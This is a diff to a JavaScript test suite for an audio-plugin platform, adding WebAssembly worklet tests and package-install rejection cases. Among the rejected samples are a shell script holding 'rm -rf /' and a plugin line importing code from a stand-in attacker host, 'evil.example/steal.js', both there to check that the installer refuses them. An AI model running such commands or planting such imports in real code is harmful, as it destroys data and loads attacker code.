@@ -6,6 +6,7 @@ import fs from 'node:fs';
 import path from 'node:path';
 import zlib from 'node:zlib';
 import { fileURLToPath } from 'node:url';
+import vm from 'node:vm';
 import { readZip, writeZip, ZipError } from '../src/zip.js';
 import { checkPluginCode, workletModule } from '../src/plugins.js';
 import { SANDBOX_CSP } from '../src/sandbox.js';
@@ -18,6 +19,7 @@ function zipFolder(dir, patch = (m) => m, extra = []) {
   const raw = patch(JSON.parse(fs.readFileSync(path.join(dir, 'plugin.json'), 'utf8')));
   const entries = [{ name: 'plugin.json', data: Buffer.from(JSON.stringify(raw)) }];
   if (raw.main && fs.existsSync(path.join(dir, raw.main))) entries.push({ name: raw.main, data: fs.readFileSync(path.join(dir, raw.main)) });
+  if (raw.wasm && fs.existsSync(path.join(dir, raw.wasm))) entries.push({ name: raw.wasm, data: fs.readFileSync(path.join(dir, raw.wasm)) });
   for (const z of raw.samples || []) if (fs.existsSync(path.join(dir, z.file))) entries.push({ name: z.file, data: fs.readFileSync(path.join(dir, z.file)) });
   return writeZip([...entries, ...extra]);
 }
@@ -76,6 +78,41 @@ test('code checks and the worklet harness', () => {
   assert.match(mod, /const gtdPluginMain = function \(gtd, registerProcessor, AudioWorkletProcessor, globalThis, self\) \{\n {2}'use strict';/);
   // the generated module is valid JavaScript
   assert.doesNotThrow(() => new Function(mod.replace(/^if \(typeof AudioWorkletGlobalScope[\s\S]*?\n\}\n/, '')));
+});
+
+/** Load a generated worklet module in a stand-in AudioWorkletGlobalScope; returns the registered processor class. */
+function loadWorklet(mod, sampleRate = 48000) {
+  const registered = {};
+  const scope = {
+    AudioWorkletGlobalScope: function () {}, sampleRate, currentFrame: 0, WebAssembly, Math, Object, Number, String, Error, Float32Array, Uint8Array,
+    AudioWorkletProcessor: class { constructor() { this.port = { postMessage: (m) => { this.posted = m; } }; } },
+    registerProcessor: (name, cls) => { registered[name] = cls; }
+  };
+  vm.runInNewContext(mod, scope);
+  return Object.values(registered)[0];
+}
+
+test('worklet harness: a plugin with WebAssembly DSP (the Rust example) compiles and runs it', () => {
+  const dir = example('rust-drive');
+  const manifest = JSON.parse(fs.readFileSync(path.join(dir, 'plugin.json'), 'utf8'));
+  const mod = workletModule({ ...manifest, params: manifest.params.map((p) => ({ type: 'number', ...p })) }, fs.readFileSync(path.join(dir, 'dsp.js'), 'utf8'), 'cd'.repeat(32), fs.readFileSync(path.join(dir, 'drive.wasm')));
+  const Harness = loadWorklet(mod);
+  const proc = new Harness({ processorOptions: { kind: 'effect', params: { drive: 1, tone: 0, mix: 1 } } });
+  const inL = Float32Array.from({ length: 128 }, (_, i) => 0.9 * Math.sin(i / 5));
+  const L = new Float32Array(128);
+  const R = new Float32Array(128);
+  assert.equal(proc.process([[inL, inL]], [[L, R]], { gtdGate: [1], gtdKill: [0], drive: [1], tone: [0], mix: [1] }), true);
+  assert.equal(proc.posted, undefined, JSON.stringify(proc.posted)); // no plugin error
+  assert.ok(L.some((v, i) => Math.abs(v - inL[i]) > 0.01), 'the drive changed the signal');
+  assert.ok(L.every((v) => Math.abs(v) <= 1), 'and kept it bounded');
+  assert.deepEqual([...R], [...L]);
+  // a module that doesn't compile fails that effect (bypassed, error reported), it doesn't break the worklet
+  const broken = loadWorklet(workletModule(manifest, fs.readFileSync(path.join(dir, 'dsp.js'), 'utf8'), 'ef'.repeat(32), Buffer.from([0, 0x61, 0x73, 0x6d, 1, 0, 0, 0, 0xff])));
+  const p2 = new broken({ processorOptions: { kind: 'effect', params: {} } });
+  assert.equal(p2.posted?.type, 'error');
+  const out = [new Float32Array(128), new Float32Array(128)];
+  p2.process([[inL, inL]], [out], { drive: [0], tone: [0], mix: [1] });
+  assert.deepEqual([...out[0]], [...inL]);
 });
 
 let srv;
@@ -146,6 +183,9 @@ test('install refuses bad packages with a clear reason', async () => {
     [zipFolder(example('tape-wobble'), (m) => ({ ...m, permissions: ['audio-processing', 'network'] })), /never granted/],
     [zipFolder(example('tape-wobble'), (m) => m, [{ name: 'extra.js', data: Buffer.from('1') }]), /Only the main file may be code/],
     [zipFolder(example('tape-wobble'), (m) => m, [{ name: 'run.sh', data: Buffer.from('rm -rf /') }]), /aren't allowed/],
+    [zipFolder(example('tape-wobble'), (m) => m, [{ name: 'extra.wasm', data: fs.readFileSync(path.join(example('rust-drive'), 'drive.wasm')) }]), /Only the wasm file named in plugin\.json/],
+    [zipFolder(example('rust-drive'), (m) => ({ ...m, wasm: 'fake.wasm' }), [{ name: 'fake.wasm', data: Buffer.from('<html>not wasm</html>') }]), /not a WebAssembly module/],
+    [zipFolder(example('rust-drive'), (m) => ({ ...m, wasm: 'gone.wasm' })), /"gone\.wasm" is not in the package/],
     [writeZip([{ name: 'plugin.json', data: fs.readFileSync(path.join(example('tape-wobble'), 'plugin.json')) }, { name: 'dsp.js', data: Buffer.from("import('https://evil.example/steal.js'); gtd.registerEffect({create(){return {process(){}}}})") }]), /uses "import"/],
     [writeZip([{ name: 'plugin.json', data: fs.readFileSync(path.join(example('kalimba'), 'plugin.json')) }, ...['c4', 'g4', 'c5', 'c6'].map((n) => ({ name: `samples/${n}.wav`, data: Buffer.from('<html>not audio</html>') }))]), /not a valid audio file/]
   ];
@@ -206,6 +246,15 @@ test('serving: worklet module, generator code as text, listed samples only; per-
   // an update replaces the files and is shown as one
   const up = await upload(user, zipFolder(example('chiptune'), (m) => ({ ...m, version: '1.1.0' })));
   assert.deepEqual(up.body.update, { from: '1.0.0' });
+});
+
+test('serving: a plugin with a wasm module gets it embedded in its worklet module', async () => {
+  await install(user, example('rust-drive'));
+  const w = await fetch(`${srv.base}/api/plugins/greanteadawy.rust-drive/worklet.js`, { headers: { cookie: user.cookie } });
+  assert.equal(w.status, 200);
+  const text = await w.text();
+  assert.ok(text.includes(JSON.stringify(fs.readFileSync(path.join(example('rust-drive'), 'drive.wasm')).toString('base64'))));
+  assert.ok(loadWorklet(text), 'the served module registers its processor');
 });
 
 test('the admin switch turns plugins off for everyone', async () => {
